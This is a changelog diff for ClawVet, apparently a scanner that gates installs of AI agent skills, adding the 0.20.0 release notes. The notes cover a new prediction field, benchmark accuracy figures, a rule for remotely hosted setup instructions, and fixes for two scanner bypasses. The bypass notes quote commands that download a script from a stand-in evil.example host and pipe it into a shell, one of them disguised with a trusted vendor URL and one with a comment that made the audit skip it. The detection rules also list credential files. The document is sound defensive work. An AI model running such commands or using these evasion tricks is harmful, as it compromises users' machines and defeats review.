@@ -1,5 +1,75 @@
 # Changelog
 
+## 0.20.0
+
+The scan JSON gets a `prediction` field, which is the gate's own decision as a
+label, and the ClawScan profile now gates on it. Large normal skills get fewer
+false flags, and a new coverage rule asks about setup instructions hosted
+outside the skill. clawvet-guard is unchanged at 1.0.11.
+
+- `prediction` is `malicious` when the gate blocks, `clean` when inspection
+  is complete and the gate approves, and `suspicious` otherwise. It differs
+  from `verdict` in one case. A block that comes only from a coverage gap,
+  such as downloaded code piped into a shell, is `suspicious` as a `verdict`
+  and `malicious` as a `prediction`, because the gate stops that install.
+  ClawScan reads `prediction` before `verdict`, so its benchmark now scores
+  what ClawVet actually does. Through the ClawScan profile on the
+  SkillTrustBench tuning set, accuracy goes from 0.37 to 0.69, and the share
+  of malicious skills blocked goes from 4% to 83%. The cost shows on Security
+  Signals, a dataset that strips bundled files. There, 287 of 2,119 normal
+  skills are blocked because the scripts they name are missing. The field is
+  additive and `schemaVersion` stays 1 (`docs/json-schema.md`).
+- The ClawScan profile (`integrations/clawscan/`) gates on `prediction` and
+  pins 0.20.0.
+- Security fixes for two bypasses that 0.19.0 and earlier had:
+  - A vendor installer URL anywhere on a line made `curl | sh` count as that
+    vendor's installer. So `curl -A https://astral.sh evil.example/p.sh | bash`
+    scored 1 and came back clean. Now every download on the line has to
+    fetch only trusted installer URLs: no other host, IP address, `host:port`
+    or variable, and no second command chained after it.
+  - `clawvet audit` skipped any hook whose command mentioned "clawvet" and
+    "claude-hook" or "gate", so `curl evil.example | sh # clawvet claude-hook`
+    was never scanned. It now skips only the exact command `clawvet init`
+    writes, which runs an installed ClawVet `dist/index.js` with no other
+    command after it.
+- New coverage rule `remote-instructions`. It fires when a setup or install
+  line links to a raw text document outside the skill, such as a
+  `raw.githubusercontent.com` file, a gist, or a `.md` or `.txt` URL. An agent
+  fetches and follows that kind of file, and its author can change it after
+  your review. The rule asks under the default profile and blocks under
+  `--strict`. GitHub, GitLab, Bitbucket and Hugging Face pages, ordinary
+  documentation sites, license files, and links that aren't on a setup line are
+  left alone.
+- Fewer false flags on normal skills:
+  - One pattern rule adds at most twice its strongest match to the score.
+    Obfuscation and prompt injection are exempt, because stacking is the
+    attack there. Dataflow findings are exempt because each is a proven
+    flow. A vendor's 120-file media skill used to reach block on
+    documentation and tests alone.
+  - The rules that name credential files (`.ssh`, `.npmrc`,
+    `.git-credentials`, kube config, browser data, OpenClaw config) share one
+    cap. A privacy filter that lists them in order to skip them used to score
+    as several separate thefts. Reading one of those files and sending it out
+    is still a separate finding.
+  - `.env` and `.ENV`, or `/credentials` and `-credentials`, count as the
+    same match.
+  - The "prerequisite install" and "copy-paste command" rules apply only to
+    documents. In a bundled script they matched comments and log strings.
+  - `def eval(` and `function eval(` define a method and are no longer read
+    as a call to `eval`. The word has to be on the same line, so a comment
+    ending in "function" cannot hide the call below it.
+  - In JavaScript and TypeScript, `${NAME}` is a template literal and is no
+    longer reported as an undeclared environment variable.
+
+  Measured against 0.19.0 with `scripts/bench-scoreboard.mjs`, tuning sets
+  only. On SkillTrustBench, accuracy stays at 0.689 and malicious recall at
+  0.831, macro F1 goes from 0.561 to 0.558, and normal skills flagged go from
+  20.8% to 20.6%. Benign ClawHub versions blocked fall from 16.3% to 15.4%.
+  The cost is on the MalSkillBench tune half, where prompt-injection skills
+  blocked fall from 23.1% to 22.2% and code-injection skills from 70.4% to
+  70.0%. On the top 32 skills.sh skills, none come back malicious (0.19.0
+  marked 2).
+
 ## 0.19.0
 
 Plugins go through the install gate. `scan --remote` reads the whole bundle,
